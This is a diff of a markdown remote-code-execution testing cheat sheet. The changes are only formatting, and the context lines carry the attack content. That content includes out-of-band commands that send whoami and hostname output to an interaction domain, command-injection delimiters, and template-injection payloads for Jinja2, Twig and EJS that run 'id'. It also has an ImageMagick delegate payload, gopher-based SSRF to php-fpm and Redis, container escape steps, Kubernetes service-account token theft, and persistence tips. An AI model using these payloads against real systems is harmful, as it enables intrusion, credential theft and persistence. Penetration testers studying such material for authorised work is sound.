@@ -54,11 +54,13 @@ domain (`*.oast.fun`); substitute it for `attacker.tld` below. Each
 invocation prints inbound DNS/HTTP hits to stdout in real time.
 
 **DNS**
+
 ```bash
 nslookup $(whoami).xyz.oast.fun
 ```
 
 **HTTP**
+
 ```bash
 curl https://xyz.oast.fun/$(hostname)
 ```
@@ -66,11 +68,13 @@ curl https://xyz.oast.fun/$(hostname)
 ### Output-Based
 
 **Direct**
+
 ```bash
 ;id;uname -a;whoami
 ```
 
 **Encoded**
+
 ```bash
 ;(id;hostname)|base64
 ```
@@ -80,7 +84,8 @@ curl https://xyz.oast.fun/$(hostname)
 ### Command Injection
 
 **Delimiters and Operators**
-- Unix: `; | || & &&`cmd` $(cmd) $() ${IFS}` newline/tab
+
+- Unix: `; | || & &&`cmd`$(cmd) $() ${IFS}` newline/tab
 - Windows: `& | || ^`
 
 **Argument Injection**
@@ -109,6 +114,7 @@ curl https://xyz.oast.fun/$(hostname)
 Identify server-side template engines: Jinja2/Twig/Blade/Freemarker/Velocity/Thymeleaf/EJS/Handlebars/Pug
 
 **Minimal Probes**
+
 ```
 Jinja2: {{7*7}} → {{cycler.__init__.__globals__['os'].popen('id').read()}}
 Twig: {{7*7}} → {{_self.env.registerUndefinedFilterCallback('system')}}{{_self.env.getFilter('id')}}
@@ -148,6 +154,7 @@ EJS: <%= global.process.mainModule.require('child_process').execSync('id') %>
 **ImageMagick/GraphicsMagick**
 
 - policy.xml may limit delegates; still test legacy vectors
+
 ```
 push graphic-context
 fill 'url(https://x.tld/a"|id>/tmp/o")'
@@ -159,35 +166,43 @@ pop graphic-context
 - PostScript in PDFs/PS: `%pipe%id` file operators
 
 **ExifTool**
+
 - Crafted metadata invoking external tools or library bugs
 
 **LaTeX**
+
 - `\write18`/`--shell-escape`, `\input` piping; pandoc filters
 
 **ffmpeg**
+
 - concat/protocol tricks mediated by compile-time flags
 
 ### SSRF to RCE
 
 **FastCGI**
+
 - `gopher://` to php-fpm (build FPM records to invoke system/exec)
 
 **Redis**
+
 - `gopher://` write cron/authorized_keys or webroot
 - Module load when allowed
 
 **Admin Interfaces**
+
 - Jenkins script console, Spark UI, Jupyter kernels reachable internally
 
 ### Container and Kubernetes
 
 **Docker**
+
 - From app RCE, inspect `/.dockerenv`, `/proc/1/cgroup`
 - Enumerate mounts and capabilities: `capsh --print`
 - Abuses: mounted docker.sock, hostPath mounts, privileged containers
 - Write to `/proc/sys/kernel/core_pattern` or mount host with `--privileged`
 
 **Kubernetes**
+
 - Steal service account token from `/var/run/secrets/kubernetes.io/serviceaccount`
 - Query API for pods/secrets; enumerate RBAC
 - Talk to kubelet on 10250/10255; exec into pods
@@ -196,10 +211,12 @@ pop graphic-context
 ## Bypass Techniques
 
 **Encoding Differentials**
+
 - URL encoding, Unicode normalization, comment insertion, mixed case
 - Request smuggling to reach alternate parsers
 
 **Binary Alternatives**
+
 - Absolute paths and alternate binaries (busybox, sh, env)
 - Windows variations (PowerShell vs CMD)
 - Constrained language bypasses
@@ -207,13 +224,16 @@ pop graphic-context
 ## Post-Exploitation
 
 **Privilege Escalation**
+
 - `sudo -l`; SUID binaries; capabilities (`getcap -r / 2>/dev/null`)
 
 **Persistence**
+
 - cron/systemd/user services; web shell behind auth
 - Plugin hooks; supply chain in CI/CD
 
 **Lateral Movement**
+
 - SSH keys, cloud metadata credentials, internal service tokens
 
 ## Testing Methodology
